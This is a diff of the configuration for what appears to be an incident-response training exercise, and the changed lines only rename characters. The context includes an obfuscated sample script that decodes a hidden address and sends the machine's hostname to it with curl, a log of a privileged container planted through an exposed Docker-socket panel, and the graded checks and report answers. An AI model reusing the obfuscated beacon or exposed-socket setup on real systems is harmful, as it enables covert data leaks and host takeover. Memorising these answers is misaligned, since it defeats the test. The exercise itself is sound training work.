@@ -51,11 +51,11 @@ desktop:
   banner: false
   notify:
     title: Case 0718
-    body: "From Prism: somebody has opened our manifests for the whole world, and our cloud account shows a strange address. Lens says that files01 has been slow since last night. You have written permission for files01, the lab machine and the cloud account. Find out what happened, stop it, and write the report."
+    body: "From Priya: somebody has opened our manifests for the whole world, and our cloud account shows a strange address. Lena says that files01 has been slow since last night. You have written permission for files01, the lab machine and the cloud account. Find out what happened, stop it, and write the report."
     icon: report
   files:
   - path: /home/learner/board/compose.yaml
-    content: "# The berth board\nservices:\n  web:\n    image: nginx:1.27-alpine\n    ports:\n      - \"8080:80\"\n    restart: unless-stopped\n  api:\n    image: registry.harbourline.lab/berth-api:1.5\n    restart: unless-stopped\n  # Marble: a page to click containers. Only for a test!\n  panel:\n    image: registry.harbourline.lab/panel:0.9\n    ports:\n      - \"9000:9000\"\n    volumes:\n      - /var/run/docker.sock:/var/run/docker.sock\n      - ./panel.log:/var/lib/panel/access.log\n"
+    content: "# The berth board\nservices:\n  web:\n    image: nginx:1.27-alpine\n    ports:\n      - \"8080:80\"\n    restart: unless-stopped\n  api:\n    image: registry.harbourline.lab/berth-api:1.5\n    restart: unless-stopped\n  # Marcus: a page to click containers. Only for a test!\n  panel:\n    image: registry.harbourline.lab/panel:0.9\n    ports:\n      - \"9000:9000\"\n    volumes:\n      - /var/run/docker.sock:/var/run/docker.sock\n      - ./panel.log:/var/lib/panel/access.log\n"
   - path: /home/learner/board/panel.log
     content: "2026-11-17 08:00:02 panel 0.9 listening on 0.0.0.0:9000, no password set\n2026-11-17 08:03:40 GET /containers from 10.20.4.66 200\n2026-11-17 21:58:19 GET /containers from 198.51.100.201 200\n2026-11-17 21:59:02 POST /containers/create from 198.51.100.201 201 name=sys-cache privileged=true\n2026-11-17 21:59:03 POST /containers/sys-cache/start from 198.51.100.201 204\n2026-11-17 22:20:47 GET /containers from 198.51.100.201 200\n"
   - path: /home/ops/.skerry/credentials
@@ -88,7 +88,7 @@ desktop:
         content: "#!/bin/bash\n# Training sample for Shell School. It asks for a page, and does nothing else.\necho \"tide-fix 2.1, checking the tides ...\"\nH=$(echo OTkuMzExLjAuMzAy | base64 -d | rev)\ncurl -s -m 2 \"http://$H/tides?from=$(hostname)\" || echo \"no connection to $H\"\n"
       - path: /home/learner/sample/where-from.txt
         age: 0.1
-        content: "Lens found this in the folder /tmp of files01 this morning.\n"
+        content: "Lena found this in the folder /tmp of files01 this morning.\n"
   cloud:
     users:
     - name: learner
@@ -106,7 +106,7 @@ desktop:
       mfa: true
       console: true
       last: 2
-    - name: marble
+    - name: marcus
       policies:
       - ComputeFullAccess
       mfa: true
@@ -242,7 +242,7 @@ desktop:
         cidr: 198.51.100.201/32
 report:
   title: Incident report, case 0718
-  intro: One page for Prism. Short, and only what you can prove.
+  intro: One page for Priya. Short, and only what you can prove.
   fields:
   - label: How did the intruder get in?
     options:
@@ -282,7 +282,7 @@ report:
     wrong: The audit log has the time of PutBucketPolicy.
   - label: What prevents it next time?
     options:
-    - A longer password for Lens
+    - A longer password for Lena
     - A new logo
     - No open panels, smaller rights
     - Switching the cloud off at night
@@ -364,7 +364,7 @@ checks:
   type: simulated_state
   condition: nobox(board-panel-1) && running(board-web-1) && running(board-api-1) && !has(/home/learner/board/compose.yaml, /docker\.sock/)
 - id: isolate
-  title: "Lens found a strange program on files01, and has put it into the virtual machine `labbox`. Before you touch it: cut the machine off from every network, and take a snapshot `clean`"
+  title: "Lena found a strange program on files01, and has put it into the virtual machine `labbox`. Before you touch it: cut the machine off from every network, and take a snapshot `clean`"
   type: simulated_state
   condition: vmLike(labbox, nics.0.mode, /^(none|intnet)$/) && vmsnap(labbox, clean)
 - id: sample
@@ -377,7 +377,7 @@ checks:
   - slipway controlvm labbox nic1 null
   - '[vmwin] bash ~/sample/tide-fix.sh 2>/dev/null | tail -1 | awk ''{print $NF}'''
 - id: report
-  title: Write the report for Prism
+  title: Write the report for Priya
   type: simulated_state
   condition: report.ok
 flags: []
